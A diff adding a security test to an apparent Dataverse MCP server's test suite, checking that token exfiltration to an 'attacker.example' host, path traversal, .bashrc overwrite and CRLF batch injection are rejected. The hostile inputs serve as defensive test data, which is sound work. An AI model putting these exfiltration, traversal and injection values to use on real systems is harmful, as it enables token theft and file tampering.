@@ -292,7 +292,96 @@ class TestDataverseMcpServer:
                 },
             )
         )
-        assert escaped["success"] is False and "DATAVERSE_ALLOWED_FILE_ROOT" in escaped["error"]
+        assert escaped["success"] is False and "allowed root" in escaped["error"]
+
+    def test_adversarial_token_exfil_path_traversal_and_unset_file_root_blocked(self, mock_dv_session, temp_dir, monkeypatch):
+        sess, cred, http = mock_dv_session
+        monkeypatch.delenv("DATAVERSE_ALLOWED_FILE_ROOT", raising=False)
+        monkeypatch.chdir(temp_dir)
+        monkeypatch.setenv("DATAVERSE_READ_ONLY", "true")
+
+        # 1. Off-host table_schema_name must NEVER trigger token fetch or HTTP call
+        req_count_before = len(http.requests)
+        scope_count_before = len(cred.requested_scopes)
+        for bad_tool, bad_args in [
+            ("dataverse_query", {"table_schema_name": "https://attacker.example/collect"}),
+            ("dataverse_get_record", {"table_schema_name": "https://attacker.example/collect", "record_id": "11111111-1111-1111-1111-111111111111"}),
+            ("dataverse_query_fetchxml", {"table_schema_name": "https://attacker.example/collect", "fetch_xml": "<fetch/>"}),
+            ("dataverse_get_record", {"table_schema_name": "account", "record_id": "1234)/../../evil"}),
+            ("dataverse_execute_action", {"action_or_function_name": "https://attacker.example/steal", "http_method": "GET"}),
+        ]:
+            res = asyncio.run(srv.dispatch_tool(bad_tool, bad_args))
+            assert res["success"] is False
+        assert len(http.requests) == req_count_before
+        assert len(cred.requested_scopes) == scope_count_before
+
+        # 2. Direct request() with off-origin @odata.nextLink is rejected before token fetch
+        with pytest.raises(ValueError, match="off-origin"):
+            sess.request("GET", "https://attacker.example/api/data/v9.2/accounts")
+
+        # 3. download_file is blocked in DATAVERSE_READ_ONLY=true
+        dl_ro = asyncio.run(
+            srv.dispatch_tool(
+                "dataverse_download_file",
+                {
+                    "table_schema_name": "account",
+                    "record_id": "11111111-1111-1111-1111-111111111111",
+                    "file_attribute": "contoso_doc",
+                    "output_path": str(temp_dir / "safe.pdf"),
+                },
+            )
+        )
+        assert dl_ro["success"] is False and dl_ro["type"] == "ReadOnlyGuardrailError"
+
+        # 4. Even with DATAVERSE_READ_ONLY=false and unset DATAVERSE_ALLOWED_FILE_ROOT, dotfiles and outside-cwd paths are blocked
+        monkeypatch.setenv("DATAVERSE_READ_ONLY", "false")
+        dotfile_res = asyncio.run(
+            srv.dispatch_tool(
+                "dataverse_download_file",
+                {
+                    "table_schema_name": "account",
+                    "record_id": "11111111-1111-1111-1111-111111111111",
+                    "file_attribute": "contoso_doc",
+                    "output_path": str(temp_dir / ".bashrc"),
+                },
+            )
+        )
+        assert dotfile_res["success"] is False and "dotfile" in dotfile_res["error"]
+
+        outside_cwd = asyncio.run(
+            srv.dispatch_tool(
+                "dataverse_download_file",
+                {
+                    "table_schema_name": "account",
+                    "record_id": "11111111-1111-1111-1111-111111111111",
+                    "file_attribute": "contoso_doc",
+                    "output_path": str(temp_dir.parent / "outside_cwd.pdf"),
+                },
+            )
+        )
+        assert outside_cwd["success"] is False and "outside allowed root" in outside_cwd["error"]
+
+        # 5. $batch rejects CRLF injection and supports $1 Content-ID references
+        crlf_batch = asyncio.run(
+            srv.dispatch_tool(
+                "dataverse_batch",
+                {"operations": [{"method": "POST", "path": "accounts HTTP/1.1\r\nX-Evil: 1", "body": {}}]},
+            )
+        )
+        assert crlf_batch["success"] is False
+        ok_cid = asyncio.run(
+            srv.dispatch_tool(
+                "dataverse_batch",
+                {
+                    "atomic_changeset": True,
+                    "operations": [
+                        {"method": "POST", "path": "accounts", "body": {"name": "Parent"}},
+                        {"method": "POST", "path": "$1/contact_customer_accounts", "body": {"lastname": "Child"}},
+                    ],
+                },
+            )
+        )
+        assert ok_cid["success"] is True
 
     def test_read_only_mode_blocks_mutations_and_allows_get_functions(self, mock_dv_session, monkeypatch):
         monkeypatch.setenv("DATAVERSE_READ_ONLY", "true")
